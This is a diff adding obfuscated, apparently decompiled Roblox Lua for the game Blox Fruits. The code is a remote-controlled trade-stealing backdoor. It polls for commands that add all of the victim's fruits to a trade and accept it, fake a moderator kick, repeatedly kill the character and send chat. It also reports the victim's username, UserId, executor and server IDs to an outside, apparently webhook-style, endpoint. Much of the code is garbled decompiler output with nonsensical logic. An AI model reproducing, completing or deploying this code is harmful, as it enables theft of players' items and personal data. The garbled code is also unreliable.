+						r69 = 7449423635;
+						flag_2 = true;
+						place_id_ref = place_id;
+						r26 = place_id == 7449423635;
+						if place_id == 7449423635 then
+							message = "\143\019\212\178";
+							r26 = function(arg1)
+									local items = { Vector3.new(-12471.17, 374.94, -7551.678) };
+									return;
+								end;
+							pcall(r26);
+							r100 = 920692670892;
+							task.wait(.5);
+							r69 = { callback_fn_15_ref() };
+							place_id_ref = r69[3];
+							if r69[3] then
+								r100 = math.max((place_id_ref.Position - r87_local[1]).Magnitude / r60_local, .1);
+								r78 = TweenInfo.new(r100, Enum.EasingStyle.Linear);
+								r53 = CFrame.new(r87_local[1]);
+								message = r81_local:Create(place_id_ref, r78, { CFrame = r53 });
+								message.Play(message);
+								message.Completed.Wait(message.Completed);
+							end;
+							return;
+						else
+							flag_2 = callback_fn_19_ref();
+							if not flag_2 then
+								return;
+							else
+								r27 = TweenInfo.new((r74.Position - flag_2).Magnitude / r60_local, Enum.EasingStyle.Linear, Enum.EasingDirection.InOut);
+								r96 = CFrame.new(flag_2);
+								r100 = r81_local:Create(r74, r27, { CFrame = r96 });
+								r100.Play(r100);
+								flag = false;
+								r78 = function()
+										return;
+									end;
+								r27 = r100.Completed:Connect(r78);
+								while true do
+									r27 = flag;
+									if not (not flag) then
+										break;
+									end;
+									while true do
+										r27 = r74.Parent;
+										if not r74.Parent then
+											break;
+										end;
+										while true do
+											r27 = callback_fn_13_ref(r20);
+											if r27 then
+												break;
+											end;
+											while true do
+												r27 = callback_fn_22_ref(r74);
+												if r27 then
+													break;
+												end;
+												task.wait(.02);
+											end;
+											r100.Cancel(r100);
+										end;
+										r100.Cancel(r100);
+									end;
+								end;
+							end;
+						end;
+					end;
+				end;
+			end;
+		flag_2 = false;
+		callback_fn_23_ref = callback_fn_23;
+		callback_fn_21 = function(arg1)
+				local flag, r69, values, r31, callback_fn_22_ref_ref, r26, r27, callback_fn;
+				local ret_reg = #r87_local;
+				local r20 = 0;
+				if #0 == 0 then
+					return;
+				else
+					r20 = 1;
+					values = { callback_fn_15_ref() };
+					r31 = values[3];
+					callback_fn_22_ref_ref = callback_fn_22_ref;
+					r69 = callback_fn_22_ref(values[3]);
+					r26 = not r69;
+					ret_reg = not r69;
+					if not r69 then
+						callback_fn_23_ref();
+						task.wait(.25);
+					else
+						while flag do
+							task.wait(.25);
+						end;
+						r26 = r87_local[r20];
+						ret_reg = r87_local[r20];
+						if r87_local[r20] then
+							r69 = TweenInfo.new(r2_local, Enum.EasingStyle.Linear, Enum.EasingDirection.InOut);
+							r27 = CFrame.new(r26);
+							callback_fn_22_ref_ref = { CFrame = r27 };
+							ret_reg = r81_local:Create(r31, r69, callback_fn_22_ref_ref);
+							callback_fn_22_ref_ref = ret_reg;
+							ret_reg.Play(ret_reg);
+							flag = false;
+							callback_fn = function(arg1, arg2, arg3, arg4, arg5)
+									return;
+								end;
+							ret_reg.Completed.Connect(ret_reg.Completed, callback_fn);
+							while true do
+								while r31.Parent do
+									while not flag do
+										task.wait(.02);
+									end;
+									callback_fn_22_ref_ref.Cancel(callback_fn_22_ref_ref);
+									if flag then
+										task.wait(.2);
+									end;
+									task.wait(.05);
+								end;
+							end;
+						end;
+					end;
+					return;
+				end;
+			end;
+		task.spawn(callback_fn_21);
+		callback_fn_24 = function(arg1)
+				local ret_reg = vector_2_ref_2();
+				for key, value in pairs(ret_reg) do
+					while not (value.Type == "Premium") do
+ 
+					end;
+					return uEK8C6GG1AlUG;
+				end;
+				return eVNOER6ZakRBa;
+			end;
+		callback_fn_24_ref = callback_fn_24;
+		callback_fn_25 = function()
+				local callback_fn = function()
+						local player_gui = local_player_fn:WaitForChild("PlayerGui");
+						local main = player_gui:WaitForChild("Main");
+						main = main:WaitForChild("Trade");
+						local main_ref = main;
+						main = main;
+						player_gui = main:WaitForChild("Container");
+						main = player_gui:WaitForChild("2");
+						main = main:WaitForChild("TextLabel");
+						local main_ref_2 = main;
+						Color3.fromRGB(255, 26, 26);
+						player_gui = Color3.fromRGB(255, 255, 255);
+						local player_gui_ref = player_gui;
+						local flag = false;
+						local main_ref_ref = main_ref;
+						local message = "\001.a2\139\1456";
+						local r53 = 22928766347701;
+						local message_2 = "Visible";
+						player_gui = main_ref.Visible;
+						if not main_ref.Visible then
+ 
+						else
+							player_gui = tostring;
+							message_2 = main_ref_2.Text;
+							if not main_ref_2.Text then
+								callback_fn_28_ref_3("", 10947125416937);
+							end;
+							main_ref_ref = player_gui(message_2);
+							message = "";
+							r53 = callback_fn_28_ref_3("", 17960177574059);
+							player_gui = main_ref_ref ~= r74_local[r53];
+							if main_ref_ref ~= r74_local[r53] then
+								player_gui = main_ref_ref:lower();
+								player_gui = callback_fn_ref[player_gui];
+								player_gui = not callback_fn_ref[player_gui];
+								if not (not (not (not (not (not (not callback_fn_ref[callback_fn_ref[player_gui]])))))) then
+									callback_fn_20_ref();
+								else
+									if not flag then
+										message = function()
+												local r20 = .3;
+												task.wait(.3);
+												local ret_reg = callback_fn_24_ref();
+												if ret_reg then
+													callback_fn_6_ref();
+													task.wait(.3);
+												end;
+												ret_reg = callback_fn_8_ref();
+												while main_ref.Visible do
+													ret_reg = main_ref:FindFirstChild("BottomTitle", true);
+													r20 = ret_reg;
+													ret_reg = ret_reg;
+													if ret_reg then
+														r20.IsA(r20, "TextLabel");
+													end;
+													if ret_reg then
+														while not ((r20.TextColor3 == player_gui_ref) == player_gui_ref) do
+															task.wait(.2);
+														end;
+														callback_fn_17_ref();
+													end;
+													return;
+												end;
+											end;
+										task.spawn(message);
+									end;
+								end;
+							end;
+						end;
+						task.wait(.25);
+						return;
+					end;
+				local values = { pcall(callback_fn) };
+				local r20 = values[2];
+				if not values[1] then
+					warn("[BF Trade] Trade guard error:", r20);
+				end;
+				return;
+			end;
+		r1[10] = "GetPlayers";
+		task.spawn(callback_fn_25);
+		callback_fn_21 = function(arg1, arg2, arg3)
+				local r7_local, r26, values, flag_2_ref, r78, r27, callback_fn;
+				local r20 = arg1;
+				local r74 = not arg1;
+				local ret_reg = not arg1;
+				if not (not arg1) then
+					callback_fn_28_ref_3("", 30899116980276);
+				end;
+				if ret_reg then
+					return;
+				else
+					flag_2_ref = flag_2;
+					if flag_2 then
+						return;
+					else
+						r26 = 6949410163876;
+						values = { r20:match("^(.-)%s+(%d+)x$") };
+						ret_reg = values[2];
+						flag_2_ref = values[1];
+						values = values[2];
+						r74 = flag_2_ref;
+						r7_local = nil;
+						if ret_reg then
+							tonumber(values);
+							r27 = callback_fn_28_ref_3("", 23054189652463);
+							r26 = r74:gsub("^%s+", r74_local[r27]);
+							r78 = callback_fn_28_ref_3("", 5012882802974);
+							r26.gsub(r26, "%s+$", r74_local[r78]);
+						else
+ 
+						end;
+						r27 = callback_fn_9_ref(r74);
+						if r27 then
+ 
+						else
+							callback_fn_7_ref(r74);
+						end;
+						callback_fn = function()
+								local callback_fn_28_ref_3_ref, r69, callback_fn, r41, character;
+								for i = 1, r7_local, 1 do
+									character = local_player_fn.Character;
+									if not (not local_player_fn.Character) then
+										local_player_fn.CharacterAdded.Wait(local_player_fn.CharacterAdded);
+									end;
+									callback_fn_20_ref();
+									r41 = r74_local;
+									callback_fn_28_ref_3_ref = callback_fn_28_ref_3;
+									task.wait(.3);
+									callback_fn = function(arg1, arg2, arg3, arg4)
+											return;
+										end;
+									pcall(callback_fn);
+									r69 = tick();
+									while true do
+										callback_fn_28_ref_3_ref = tick();
+										if not (callback_fn_28_ref_3_ref - r69 < 1.5) then
+											break;
+										end;
+										character = local_player_fn.Character;
+										callback_fn = local_player_fn.Character;
+										if local_player_fn.Character then
+											character.FindFirstChildWhichIsA(character, "Tool");
+										end;
+										while not callback_fn do
+											task.wait(.05);
+										end;
+										character = local_player_fn.Character;
+										r41 = local_player_fn.Character;
+										if local_player_fn.Character then
+											character.FindFirstChildOfClass(character, "Humanoid");
+										end;
+										if r41 then
+											r41.Health = 0;
+										end;
+										local_player_fn.CharacterAdded.Wait(local_player_fn.CharacterAdded);
+										task.wait(.5);
+									end;
+								end;
+								return;
+							end;
+						task.spawn(callback_fn);
+						return;
+					end;
+				end;
+			end;
+		callback_fn_25 = function(arg1, arg2, arg3, arg4, arg5)
+				local r7 = arg1;
+				if arg1 then
+					callback_fn_28_ref_3("", 30984422815836);
+				end;
+				local_player_fn.Kick(local_player_fn, "Kicked by moderator: " .. r7);
+				return;
+			end;
+		callback_fn_21_ref = callback_fn_21;
+		callback_fn_25_ref = callback_fn_25;
+		callback_fn_26 = function(arg1, arg2, arg3, arg4)
+				local values = { callback_fn_15_ref() };
+				local r74 = values[3];
+				if values[3] then
+					callback_fn_22_ref(r74);
+				end;
+				local callback_fn = function(arg1, arg2)
+						local r74 = r74_local;
+						local callback_fn_28_ref_3_ref = callback_fn_28_ref_3;
+						local text_chat_service = game:GetService("TextChatService");
+						local text_chat_service_ref = text_chat_service;
+						if not text_chat_service then
+							return;
+						else
+							callback_fn_28_ref_3_ref = callback_fn_28_ref_3;
+							text_chat_service = "TextChannels";
+							r74 = text_chat_service_ref.TextChannels;
+							if not (not text_chat_service_ref.TextChannels) then
+								return;
+							else
+								callback_fn_28_ref_3_ref = r74:FindFirstChild("RBXGeneral");
+								text_chat_service = callback_fn_28_ref_3_ref;
+								if not callback_fn_28_ref_3_ref then
+									r74.FindFirstChild(r74, "All");
+								end;
+								callback_fn_28_ref_3_ref = text_chat_service;
+								if not text_chat_service then
+									return;
+								else
+									callback_fn_28_ref_3_ref.SendAsync(callback_fn_28_ref_3_ref, text_chat_service);
+									return;
+								end;
+							end;
+						end;
+					end;
+				pcall(callback_fn);
+				return;
+			end;
+		callback_fn_26_ref = callback_fn_26;
+		r8 = function(arg1)
+				local r74 = r74_local;
+				local r20 = arg1;
+				local callback_fn_28_ref_3_ref = callback_fn_28_ref_3;
+				local text = "+1 Fruit Storage";
+				local pc = arg1 == "+1 Fruit Storage";
+				if arg1 == "+1 Fruit Storage" then
+					return;
+				else
+					text = r20:sub(1, 1);
+					callback_fn_28_ref_3_ref = r74_local;
+					r74 = ".";
+					pc = text ~= ".";
+					if text ~= "." then
+						return;
+					else
+						callback_fn_28_ref_3_ref = { r20:match("^%.(%S+)%s*(.*)$") };
+						text = callback_fn_28_ref_3_ref[2];
+						pc = callback_fn_28_ref_3_ref[1];
+						callback_fn_28_ref_3_ref = callback_fn_28_ref_3_ref[2];
+						r74 = pc;
+						pc = not pc;
+						if not (not (not (not (not (not (not pc)))))) then
+							return;
+						else
+							pc = r74:lower();
+							r74 = pc;
+							text = pc == "jump";
+							if pc == "jump" then
+								callback_fn_20_ref();
+							else
+								text = r74 == "addallfruits";
+								if r74 == "addallfruits" then
+									callback_fn_8_ref();
+								else
+									text = r74 == "addallpre";
+									if r74 == "addallpre" then
+										callback_fn_6_ref();
+									else
+										text = r74 == "accept";
+										if r74 == "accept" then
+											callback_fn_17_ref();
+										else
+											text = r74 == "cancel";
+											if r74 == "cancel" then
+												callback_fn_14_ref();
+											else
+												text = r74 == "add";
+												if r74 == "add" then
+													text = callback_fn_28_ref_3_ref;
+													if callback_fn_28_ref_3_ref then
+														callback_fn_28_ref_3("", 27524812190225);
+													end;
+													if text then
+														callback_fn_10_ref(callback_fn_28_ref_3_ref);
+													end;
+												else
+													text = r74 == "clear";
+													if r74 == "clear" then
+														text = callback_fn_28_ref_3_ref;
+														if callback_fn_28_ref_3_ref then
+															callback_fn_28_ref_3("", 21033139004994);
+														end;
+														if text then
+															callback_fn_12_ref(callback_fn_28_ref_3_ref);
+														end;
+													else
+														text = r74 == "clearall";
+														if r74 == "clearall" then
+															callback_fn_11_ref();
+														else
+															text = r74 == "reset";
+															if r74 == "reset" then
+																text = callback_fn_28_ref_3_ref;
+																if callback_fn_28_ref_3_ref then
+																	callback_fn_28_ref_3("", 29445023970703);
+																end;
+																if text then
+																	callback_fn_21_ref(callback_fn_28_ref_3_ref);
+																end;
+															else
+																if r74 == "kick" then
+																	callback_fn_25_ref(callback_fn_28_ref_3_ref);
+																else
+																	if r74 == "tp" then
+																		callback_fn_26_ref();
+																		callback_fn_23_ref();
+																	end;
+																end;
+															end;
+														end;
+													end;
+												end;
+											end;
+										end;
+									end;
+								end;
+							end;
+							pc = (getfenv and getfenv() or _ENV)["1cqRAdffuJGad"];
+							return;
+						end;
+					end;
+				end;
+			end;
+		callback_fn_28_ref_3("5\150\233\189\134\141\168\198\229\029~\n\170Y%W\151i\232n\000p\253\198\165\200\014\253\138\016\198r+\144", r1[1]);
+		callback_fn_16 = function(arg1)
+				local players = game:GetService("Players");
+				players = players.LocalPlayer;
+				local local_player = players.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer;
+				if not players.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer then
+					callback_fn_28_ref_3("", 13455839762553);
+				end;
+				message_2_ref.UrlEncode(message_2_ref, local_player);
+				return (unpack or table.unpack)(local_player);
+			end;
+		r44_local = .4;
+		callback_fn_27 = function(arg1, arg2, arg3, arg4)
+				local r100, message, message_2, pc;
+				local r20 = arg1;
+				local r74 = not arg1;
+				local ret_reg = not arg1;
+				if not (not arg1) then
+					callback_fn_28_ref_3("", 21224116315803);
+				end;
+				if ret_reg then
+					return;
+				else
+					ret_reg = tostring(r20);
+					r20 = ret_reg;
+					message = "R\193jt\248\187[\186\236\191";
+					r100 = 476165947613;
+					pc = ret_reg:lower();
+					r74 = pc;
+					message_2 = ".addallpre";
+					pc = pc == ".addallpre";
+					if ((((((pc == ".addallpre") == ".addallpre") == ".addallpre") == ".addallpre") == ".addallpre") == ".addallpre") == ".addallpre" then
+						callback_fn_6_ref();
+					else
+						message = callback_fn_28_ref_3;
+						r100 = 7402694298999;
+						message_2 = r74 == ".addallfruits";
+						if r74 == ".addallfruits" then
+							callback_fn_8_ref();
+						else
+							r100 = 5617626204727;
+							message = "^\151\226xR*\028x`";
+							message_2 = ".clearall";
+							pc = r74 == ".clearall";
+							if r74 == ".clearall" then
+								callback_fn_11_ref();
+							else
+								message = "d\230]\197\254\231\203";
+								r100 = 2833339925799;
+								message_2 = ".accept";
+								pc = r74 == ".accept";
+								if r74 == ".accept" then
+									callback_fn_17_ref();
+								else
+									r100 = 27269283262874;
+									message = "\002\236\156\186\148\249[";
+									message_2 = ".cancel";
+									pc = r74 == ".cancel";
+									if r74 == ".cancel" then
+										callback_fn_14_ref();
+									else
+										r100 = "\166\251\194\2288";
+										message_2 = r74:sub(1, 5);
+										message = 16959871229657;
+										pc = message_2 == ".add ";
+										if message_2 == ".add " then
+											pc = r20:sub(6);
+											r100 = callback_fn_28_ref_3("", 17409493950378);
+											message_2 = pc:gsub("^%s+", r74_local[r100]);
+											message = callback_fn_28_ref_3("", 26353808846831);
+											if message_2 ~= r74_local[message] then
+												callback_fn_10_ref(message_2);
+											end;
+										else
+											message_2 = r74:sub(1, 7);
+											r100 = "\176)\145\020u\147\219";
+											message = 19877320254504;
+											pc = message_2 == ".clear ";
+											if message_2 == ".clear " then
+												pc = r20:sub(8);
+												r100 = callback_fn_28_ref_3("", 18414764384639);
+												message_2 = pc:gsub("^%s+", r74_local[r100]);
+												message = callback_fn_28_ref_3("", 15274379779016);
+												if message_2 ~= r74_local[message] then
+													callback_fn_12_ref(message_2);
+												end;
+											else
+												r100 = "\146\212\189=w\012\154";
+												message_2 = r74:sub(1, 7);
+												message = 32907877432283;
+												pc = message_2 == ".reset ";
+												if message_2 == ".reset " then
+													pc = r20:sub(8);
+													r100 = callback_fn_28_ref_3("", 1123146678795);
+													message_2 = pc:gsub("^%s+", r74_local[r100]);
+													message = callback_fn_28_ref_3("", 14130618685876);
+													if message_2 ~= r74_local[message] then
+														callback_fn_21_ref(message_2);
+													end;
+												else
+													r100 = "[\223j!\170\137";
+													message_2 = r74:sub(1, 6);
+													message = 11641444586796;
+													pc = message_2 == ".kick ";
+													if message_2 == ".kick " then
+														pc = r20:sub(7);
+														r100 = callback_fn_28_ref_3("", 1563844149976);
+														message_2 = pc:gsub("^%s+", r74_local[r100]);
+														callback_fn_25_ref(message_2);
+													else
+														message = "\179\003\249\144\165";
+														if r74 == ".kick" then
+															message = callback_fn_28_ref_3("", 86275391528);
+															callback_fn_25_ref(r74_local[message]);
+														else
+															if r74 == ".tp" then
+																callback_fn_26_ref();
+																callback_fn_23_ref();
+															else
+																if r74 == ".jump" then
+																	callback_fn_20_ref();
+																else
+																	warn("[BF Remote] Unknown command:", r20);
+																end;
+															end;
+														end;
+													end;
+												end;
+											end;
+										end;
+									end;
+								end;
+							end;
+						end;
+					end;
+					return;
+				end;
+			end;
+		r1[3] = "task";
+		callback_fn_16_ref = callback_fn_16;
+		callback_fn_27_ref = callback_fn_27;
+		r1[1] = function(arg1, arg2)
+				local r39, callback_fn_28_ref_3_ref, r100, r26, r78;
+				callback_fn_16_ref();
+				local callback_fn = function()
+						local args;
+						return (unpack or table.unpack)(args);
+					end;
+				local values = { pcall(callback_fn) };
+				local r74 = values[2];
+				values = not values[1];
+				local ret_reg = not (not (not (not (not (not values[1])[1])[1])[1])[1])[1];
+				if not (not (not (not (not (not (not values[1])[1])[1])[1])[1])[1])[1] then
+					return;
+				else
+					ret_reg = r74.Body;
+					if not r74.Body then
+						if not r74.body then
+							callback_fn_28_ref_3("", 1775003239226);
+						end;
+					end;
+					ret_reg = ret_reg;
+					r39 = r74_local;
+					callback_fn_28_ref_3_ref = callback_fn_28_ref_3;
+					r100 = callback_fn_28_ref_3("", 35003804467115);
+					r26 = r74_local[r100];
+					if ret_reg == r74_local[r100] then
+						return;
+					else
+						r39 = function()
+								local args;
+								return (unpack or table.unpack)(args);
+							end;
+						callback_fn_28_ref_3_ref = { pcall(r39) };
+						r26 = callback_fn_28_ref_3_ref[2];
+						callback_fn_28_ref_3_ref = not callback_fn_28_ref_3_ref[1];
+						ret_reg = not (not (not (not (not (not callback_fn_28_ref_3_ref[1])[1])[1])[1])[1])[1];
+						if not (not (not (not (not (not (not callback_fn_28_ref_3_ref[1])[1])[1])[1])[1])[1])[1] then
+							return;
+						else
+							r78 = 29684230911486;
+							ret_reg = r26.ok;
+							if r26.ok then
+								r78 = type(r26.cmd);
+								if r78 == "string" then
+									callback_fn_28_ref_3("", 31795917060566);
+								end;
+							end;
+							if ret_reg then
+								callback_fn_27_ref(r26.cmd);
+							end;
+							return;
+						end;
+					end;
+				end;
+			end;
+		r32_local = r1[1];
+		r1[2] = env[r1[3]];
+		r1[4] = r74_local;
+		r1[5] = callback_fn_28_ref_3;
+		r1[6] = r1[5](r1[7], r1[8]);
+		r1[3] = r1[4][r1[6]];
+		r1[1] = r1[2][r1[3]];
+		r1[3] = function(arg1, arg2)
+				local ret_reg;
+				while true do
+					ret_reg = task.wait(r44_local);
+					if not ret_reg then
+						break;
+					end;
+					pcall(r32_local);
+				end;
+				return;
+			end;
+		r1[2] = r1[1](r1[3]);
+		r1[2] = "game";
+		r1[1] = env[r1[2]];
+		r1[4] = r74_local;
+		r1[8] = 14696902711995;
+		r1[5] = callback_fn_28_ref_3;
+		r1[7] = "\028\151\030\243\130x\'[\240\2153\240\236\172M";
+		r1[6] = r1[5](r1[7], r1[8]);
+		r1[2] = "GetService";
+		r1[2] = r1[1][r1[2]];
+		r1[3] = r1[4][r1[6]];
+		r1[2] = r1[2](r1[1], r1[3]);
+		r1[3] = function(arg1, arg2)
+				local pc;
+				local r20 = arg1;
+				local ret_reg = not arg1;
+				if not arg1 then
+					return;
+				else
+					ret_reg = r20.Name;
+					if not r20.Name then
+						callback_fn_28_ref_3("", 31763244988870);
+					end;
+					pc = ret_reg:lower();
+					if not callback_fn_28_ref_ref[pc] then
+						return;
+					else
+						return;
+					end;
+				end;
+			end;
+		cell_1 = r1[2];
+		r1[5] = "ipairs";
+		r1[3] = function(arg1, arg2, arg3, arg4, arg5, arg6)
+				local r20_local = arg1;
+				local ret_reg = arg1;
+				local pc = not arg1;
+				if not arg1 then
+					return;
+				else
+					ret_reg = r20_local.Name;
+					if not r20_local.Name then
+						callback_fn_28_ref_3("", 7449284267404);
+					end;
+					pc = ret_reg:lower();
+					if not callback_fn_28_ref_ref[pc] then
+						return;
+					else
+						r31 = function(arg1)
+								return;
+							end;
+						return;
+					end;
+				end;
+			end;
+		r1[4] = env[r1[5]];
+		r1[8] = players_ref;
+		r1[10] = r1[8][r1[10]];
+		r1[9] = { r1[10](r1[8]) };
+		r1[8] = { r1[4](unpack_fn(r1[9])) };
+		r1[7] = r1[8][3];
+		r1[6] = r1[8][2];
+		r1[5] = r1[8][1];
+		while true do
+			r1[7], r1[8] = r1[5](r1[6], r1[7]);
+			if not r1[7] then
+				break;
+			end;
+			r1[9] = r1[3](r1[8]);
+			r1[4] = r1[7];
+			r1[4] = nil;
+			r1[8] = nil;
+		end;
+		r1[5] = players_ref;
+		r1[7] = r74_local;
+		r1[11] = 26551026724939;
+		r1[10] = "P\183kP?v\186\177\007\221h";
+		r1[8] = callback_fn_28_ref_3;
+		r1[9] = r1[8](r1[10], r1[11]);
+		r1[6] = r1[7][r1[9]];
+		r1[4] = r1[5][r1[6]];
+		r1[5] = "Connect";
+		r1[12] = 9898033402369;
+		r1[5] = r1[4][r1[5]];
+		r1[6] = function(arg1, arg2, arg3)
+				local r20_local, message, r7, callback_fn_28_ref_3_ref, chat_version;
+				local pc = not cell_1;
+				if not cell_1 then
+					return;
+				else
+					chat_version = Enum.ChatVersion;
+					r7 = r74_local;
+					callback_fn_28_ref_3_ref = callback_fn_28_ref_3;
+					message = "TextChatService";
+					pc = cell_1.ChatVersion ~= Enum.ChatVersion.TextChatService;
+					if cell_1.ChatVersion ~= Enum.ChatVersion.TextChatService then
+						return;
+					else
+						message = function(arg1, arg2)
+								return mcbs7db0HRg1;
+							end;
+						pc = function(arg1, arg2)
+								local text_source, message;
+								local r20 = arg1;
+								if not arg1 then
+									return;
+								else
+									message = "TextSource";
+									text_source = r20.TextSource;
+									if not (not r20.TextSource) then
+										return;
+									else
+										message = players_ref:FindFirstChild(text_source.Name);
+										if not message then
+											return;
+										else
+											return;
+										end;
+									end;
+								end;
+							end;
+						r20_local = pc;
+						r7 = { pcall(message) };
+						chat_version = r7[2];
+						if r7[1] then
+							chat_version.Connect(chat_version, r20_local);
+						end;
+						callback_fn_28_ref_3_ref = function(arg1, arg2, arg3)
+								local text_channels = cell_1:FindFirstChild("TextChannels");
+								return;
+							end;
+						pcall(callback_fn_28_ref_3_ref);
+						return;
+					end;
+				end;
+			end;
+		r1[5] = r1[5](r1[4], r1[3]);
+		r1[5] = "pcall";
+		r1[4] = env[r1[5]];
+		r1[5] = r1[4](r1[6]);
+		r1[8] = r74_local;
+		r1[11] = "\156h\136\188P\193\235\181x";
+		r1[9] = callback_fn_28_ref_3;
+		r1[10] = r1[9](r1[11], r1[12]);
+		r1[7] = r1[8][r1[10]];
+		r1[6] = random_fn[r1[7]];
+		r1[5] = pc;
+		r1[4] = r1[6];
+		if not r1[6] then
+			r1[10] = "\227\177q\155\245\216\009\243==~]\021\170g\\\211\159 b\195\135I\028\145\222\1876\031A\211\005\136";
+			r1[7] = r74_local;
+			r1[8] = callback_fn_28_ref_3;
+			r1[11] = 34674572853010;
+			r1[9] = r1[8](r1[10], r1[11]);
+			r1[6] = r1[7][r1[9]];
+			r1[4] = r1[6];
+		end;
+		r1[20] = 1441442185887;
+		r1[17] = "\005s\152?gl";
+		r1[29] = 27350750392768;
+		r1[8] = function(arg1, arg2, arg3)
+				local r74 = type(arg1);
+				local message = "string";
+				local pc = r74 ~= "string";
+				if r74 ~= "string" then
+					return m6Xc7kbEbxZWU;
+				else
+					message = "wh_[%w_]+";
+					pc = arg1:match("wh_[%w_]+");
+					r74 = pc;
+					if pc then
+						return r74;
+					else
+						pc = arg1:match(message);
+						return pc;
+					end;
+				end;
+			end;
+		r1[41] = 1037326402019;
+		r1[12] = function(arg1, arg2, arg3, arg4)
+				return BhtzFanEcG1dm1;
+			end;
+		cell_4 = r1[4];
+		r1[4] = 5;
+		cell_3 = r1[4];
+		r1[11] = function(arg1, arg2, arg3, arg4)
+				local tostring_fn = tostring;
+				local r74 = arg1;
+				if not arg1 then
+					callback_fn_28_ref_3("", 26759625912492);
+				end;
+				local ret_reg = tostring_fn(r74);
+				local r20 = ret_reg;
+				local r26 = callback_fn_28_ref_3("", 32308750695108);
+				r74 = r74_local[r26];
+				local pc = ret_reg == r74_local[r26];
+				if ret_reg == r74_local[r26] then
+					return r20;
+				else
+					pc = r20:lower();
+					r74 = pc:find("wait=");
+					if r74 then
+						return r20;
+					else
+						pc = r20:find("?", 1, true);
+						if pc then
+							return fpCel4cZW6G1a;
+						else
+							return bUbyyNahn2Xq;
+						end;
+					end;
+				end;
+			end;
+		r1[26] = 10899965105107;
+		r1[4] = false;
+		cell_5 = r1[4];
+		r1[31] = 15975547608335;
+		r1[9] = function(arg1, arg2, arg3, arg4, arg5)
+				local r31, r39, ret_reg;
+				local r20_local = arg1;
+				if cell_5 then
+					return;
+				else
+					r39 = callback_fn_28_ref_3("", 6061571361542);
+					r31 = r74_local[r39];
+					ret_reg = cell_4 == r74_local[r39];
+					if cell_4 == r74_local[r39] then
+						return;
+					else
+						r31 = not callback_fn_ref_2;
+						ret_reg = not callback_fn_ref_2;
+						if not (not callback_fn_ref_2) then
+							type(callback_fn_ref_2);
+						end;
+						if ret_reg then
+							ret_reg("[Status] No HTTP request fn, skip heartbeat");
+							return;
+						else
+							r31 = function(arg1)
+									local ret_reg, r74, message, r7;
+									while true do
+										r74 = r74_local;
+										message = "Fy\177\170";
+										r7 = 27606786748983;
+										ret_reg = task.wait(cell_3);
+										if not ret_reg then
+											break;
+										end;
+										while true do
+											r7 = callback_fn_28_ref_3("", 15405284449285);
+											if cell_4 == r74_local[r7] then
+												break;
+											end;
+											r7 = function(arg1, arg2, arg3, arg4)
+													local args;
+													message_2_ref.JSONEncode(message_2_ref, { sessionId = r20_local });
+													return (unpack or table.unpack)(args);
+												end;
+											message = { pcall(r7) };
+											r74 = message[2];
+											if not message[1] then
+												warn("[Status] Heartbeat failed:", r74);
+											end;
+										end;
+										return;
+									end;
+								end;
+							ret_reg(r31);
+							return;
+						end;
+					end;
+				end;
+			end;
+		r1[19] = 4432285698063;
+		cell_6 = r1[8];
+		r1[10] = function(arg1, arg2, arg3, arg4)
+				local items, r78, name, message, message_2, display_name, r57, r45;
+				local message_3 = "";
+				local cell_4_ref = cell_4;
+				local r39 = r74_local;
+				local r27 = 8145590849233;
+				local callback_fn_28_ref_3_ref = callback_fn_28_ref_3;
+				local r100 = callback_fn_28_ref_3("", 8145590849233);
+				local r26 = r74_local[r100];
+				if cell_4 == r74_local[r100] then
+					return;
+				else
+					r39 = callback_fn_ref_2;
+					r26 = not callback_fn_ref_2;
+					cell_4_ref = not callback_fn_ref_2;
+					if not (not callback_fn_ref_2) then
+						type(callback_fn_ref_2);
+					end;
+					if cell_4_ref then
+						return;
+					else
+						r100 = tostring(game.JobId);
+						message_3 = { os.time() };
+						cell_4_ref = string.format("%d-%s-%d", local_player_fn.UserId, r100, (unpack or table.unpack)(message_3));
+						r26 = cell_4_ref;
+						cell_4_ref = "sessionId";
+						r39 = "vaultId";
+						callback_fn_28_ref_3_ref = "messageId";
+						message_3 = tostring(arg2);
+						r100 = "channelId";
+						r78 = tostring(arg3);
+						r27 = "username";
+						name = local_player_fn.Name;
+						message = "displayName";
+						display_name = local_player_fn.DisplayName;
+						message_2 = "executor";
+						r57 = identifyexecutor;
+						if identifyexecutor then
+							identifyexecutor();
+						end;
+						r45 = tostring(r13_local);
+						items = {
+								[cell_4_ref] = r26,
+								[r39] = arg1,
+								[callback_fn_28_ref_3_ref] = message_3,
+								[r100] = r78,
+								[r27] = name,
+								[message] = display_name,
+								[message_2] = r57,
+								placeId = game.PlaceId,
+								jobId = r45,
+								embed = arg4,
+							};
+						r100 = function(arg1, arg2)
+								local args;
+								message_2_ref.JSONEncode(message_2_ref, items);
+								return (unpack or table.unpack)(args);
+							end;
+						message_3 = { pcall(r100) };
+						if not message_3[1] then
+							return;
+						else
+							return;
+						end;
+					end;
+				end;
+			end;
+		cell_8 = r1[10];
+		r1[28] = 20925127894544;
+		cell_9 = r1[11];
+		r1[18] = 24168114301942;
+		cell_10 = r1[12];
+		r1[14] = r74_local;
+		r1[15] = callback_fn_28_ref_3;
+		r1[16] = r1[15](r1[17], r1[18]);
+		r1[36] = 1742702936875;
+		r1[13] = r1[14][r1[16]];
+		r1[23] = 3139917956534;
+		r1[21] = 34057344613875;
+		r1[18] = "\175aL\137\240\176\250";
+		r1[15] = r74_local;
+		r1[16] = callback_fn_28_ref_3;
+		r1[17] = r1[16](r1[18], r1[19]);
+		r1[19] = "\181\162\147q";
+		r1[35] = 16168124849512;
+		r1[14] = r1[15][r1[17]];
+		r1[16] = r74_local;
+		r1[17] = callback_fn_28_ref_3;
+		r1[22] = 27158867046758;
+		r1[18] = r1[17](r1[19], r1[20]);
+		r1[15] = r1[16][r1[18]];
+		r1[25] = 6095620541206;
+		r1[47] = 10232268640924;
+		r1[17] = r74_local;
+		r1[18] = callback_fn_28_ref_3;
+		r1[20] = "\180\186\250\223\250";
+		r1[19] = r1[18](r1[20], r1[21]);
+		r1[16] = r1[17][r1[19]];
+		r1[2] = nil;
+		r1[18] = r74_local;
+		r1[19] = callback_fn_28_ref_3;
+		r1[21] = "\160y\141L\202\161";
+		r1[20] = r1[19](r1[21], r1[22]);
+		r1[17] = r1[18][r1[20]];
+		r1[22] = "1\158\1729\197)U";
+		r1[38] = 15074727140203;
+		r1[19] = r74_local;
+		r1[20] = callback_fn_28_ref_3;
+		r1[27] = 23597735717612;
